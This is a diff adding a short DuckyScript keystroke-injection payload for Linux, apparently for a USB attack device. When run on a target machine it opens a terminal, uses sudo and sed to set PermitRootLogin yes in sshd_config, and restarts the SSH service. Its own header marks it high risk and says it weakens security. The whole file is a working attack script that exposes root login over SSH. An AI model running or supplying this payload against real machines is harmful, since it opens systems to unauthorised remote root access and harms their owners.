@@ -1,0 +1,10 @@
+REM TITLE: Allows SSH root login with PermitRootLogin yes and restarts sshd
+REM OS: Linux
+REM RISK: high - weakens security
+REM REQUIRES: Linux terminal, sudo password
+REM USAGE: arm + run on the target; type your password when prompted
+DELAY 500
+CTRL ALT t
+DELAY 1000
+STRINGLN sudo sed -i 's/^#*PermitRootLogin.*/PermitRootLogin yes/' /etc/ssh/sshd_config
+STRINGLN sudo systemctl restart ssh
